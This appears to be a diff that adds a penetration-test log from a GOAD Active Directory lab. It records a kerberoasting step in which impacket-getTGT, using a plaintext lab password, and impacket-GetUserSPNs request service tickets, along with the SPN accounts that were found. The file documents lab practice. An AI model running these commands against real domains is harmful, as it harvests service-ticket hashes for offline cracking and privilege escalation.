@@ -1,0 +1,20 @@
+# 2026-06-27T06:35:36-10:00
+# phase: 4.3_privilege-escalation
+# tag:   02_kerberoast-north
+# command: cd /tmp && impacket-getTGT north.sevenkingdoms.local/brandon.stark:iseedeadpeople -dc-ip 192.168.56.11 && KRB5CCNAME=/tmp/brandon.stark.ccache impacket-GetUserSPNs -k -no-pass -dc-ip 192.168.56.11 -dc-host winterfell.north.sevenkingdoms.local -request -outputfile /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_north.txt north.sevenkingdoms.local/
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Saving ticket in brandon.stark.ccache
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+ServicePrincipalName                                 Name         MemberOf                                                    PasswordLastSet             LastLogon                   Delegation  
+---------------------------------------------------  -----------  ----------------------------------------------------------  --------------------------  --------------------------  -----------
+HTTP/eyrie.north.sevenkingdoms.local                 sansa.stark  CN=Stark,CN=Users,DC=north,DC=sevenkingdoms,DC=local        2026-04-14 21:07:45.488582  <never>                                 
+CIFS/thewall.north.sevenkingdoms.local               jon.snow     CN=Night Watch,CN=Users,DC=north,DC=sevenkingdoms,DC=local  2026-04-14 21:07:58.535072  <never>                     constrained 
+HTTP/thewall.north.sevenkingdoms.local               jon.snow     CN=Night Watch,CN=Users,DC=north,DC=sevenkingdoms,DC=local  2026-04-14 21:07:58.535072  <never>                     constrained 
+MSSQLSvc/castelblack.north.sevenkingdoms.local       sql_svc                                                                  2026-04-14 21:08:07.956761  2026-06-27 04:48:16.681442              
+MSSQLSvc/castelblack.north.sevenkingdoms.local:1433  sql_svc                                                                  2026-04-14 21:08:07.956761  2026-06-27 04:48:16.681442              
+
+
+
